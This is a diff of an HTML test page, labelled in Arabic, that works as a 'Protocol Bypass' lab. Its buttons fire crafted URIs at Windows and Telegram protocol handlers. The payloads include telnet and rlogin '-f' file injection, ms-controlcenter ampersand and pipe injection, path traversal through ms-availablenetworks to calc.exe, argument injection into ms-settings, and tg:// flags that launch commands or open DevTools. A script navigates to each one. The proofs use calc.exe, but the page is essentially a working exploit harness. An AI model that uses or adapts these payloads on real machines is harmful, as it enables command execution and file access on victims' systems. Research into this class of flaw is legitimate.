@@ -1,52 +1,29 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Bounty Hunter Protocol Lab</title>
+    <title>Protocol Refiner Lab</title>
     <style>
-        body { background: #0a0a0a; color: #00ff41; font-family: monospace; padding: 20px; }
-        .target-card { border: 1px dashed #00ff41; padding: 15px; margin: 10px; background: #111; }
-        .payload-btn { background: #ff0000; color: white; border: none; padding: 10px; cursor: pointer; margin: 5px; font-weight: bold; }
-        .payload-btn:hover { background: #00ff41; color: black; }
-        h2 { color: #ff00ff; border-bottom: 1px solid #ff00ff; }
+        body { background: #000; color: #0f0; text-align: center; padding: 50px; font-family: monospace; }
+        .btn { padding: 15px; margin: 10px; background: red; color: white; border: none; cursor: pointer; width: 400px; }
     </style>
 </head>
 <body>
+    <h1>Protocol Bypass Test - v5.0</h1>
+    
+    <button class="btn" onclick="run('ms-availablenetworks:C:\\Windows\\System32\\calc.exe')">1. تشغيل Calc مسار مباشر</button>
 
-    <h1>Protocol Exploitation Lab (System Targets)</h1>
+    <button class="btn" onclick="run('ms-controlcenter:url=calc.exe')">2. حقن URL Parameter</button>
+    <button class="btn" onclick="run('ms-controlcenter://test%22%20%7C%20calc.exe')">3. حقن Pipe (|) مشفر</button>
 
-    <div class="target-card">
-        <h2>1. Telnet/Rlogin (Rundll32 Injection)</h2>
-        <p>الأمر المستهدف: url.dll,TelnetProtocolHandler %l</p>
-        <button class="payload-btn" onclick="run('telnet://127.0.0.1%20-f%20calc.exe')">حقن ملف Log (Calc)</button>
-        <button class="payload-btn" onclick="run('rlogin://-f%20notepad.exe')">حقن Rlogin</button>
-    </div>
+    <button class="btn" onclick="run('telnet://127.0.0.1%20-f%20C:/Windows/System32/drivers/etc/hosts')">4. تلنت (فتح ملف Hosts)</button>
 
-    <div class="target-card">
-        <h2>2. ShellHost.exe (ms-controlcenter)</h2>
-        <p>الأمر المستهدف: ShellHost.exe url=%1</p>
-        <button class="payload-btn" onclick="run('ms-controlcenter://&calc.exe')">حقن & Calc</button>
-        <button class="payload-btn" onclick="run('ms-controlcenter://\u0022&calc.exe\u0022')">حقن Quotes</button>
-    </div>
-
-    <div class="target-card">
-        <h2>3. LaunchWinApp (Settings)</h2>
-        <p>الأهداف: ms-settings-connectabledevices / ms-availablenetworks</p>
-        <button class="payload-btn" onclick="run('ms-availablenetworks:../../../../Windows/System32/calc.exe')">Path Traversal</button>
-        <button class="payload-btn" onclick="run('ms-settings-displays-topology:test\u0022 --args calc.exe')">Argument Injection</button>
-    </div>
-
-    <div class="target-card">
-        <h2>4. Telegram Desktop (tg)</h2>
-        <p>الأمر المستهدف: Telegram.exe -- %1</p>
-        <button class="payload-btn" onclick="run('tg://test/--cmd=calc.exe')">حقن Command Flag</button>
-    </div>
+    <button class="btn" onclick="run('tg://test/ --open-devtools')">5. تيليجرام (فتح DevTools)</button>
 
     <script>
         function run(url) {
-            console.log("Testing Payload: " + url);
-            // فتح في نافذة صغيرة عشان رسالة الـ Open تظهر وتثبت
-            window.open(url, '_blank', 'width=100,height=100');
+            console.log("🔥 محاولة اختراق: " + url);
+            window.location.href = url;
         }
     </script>
 </body>
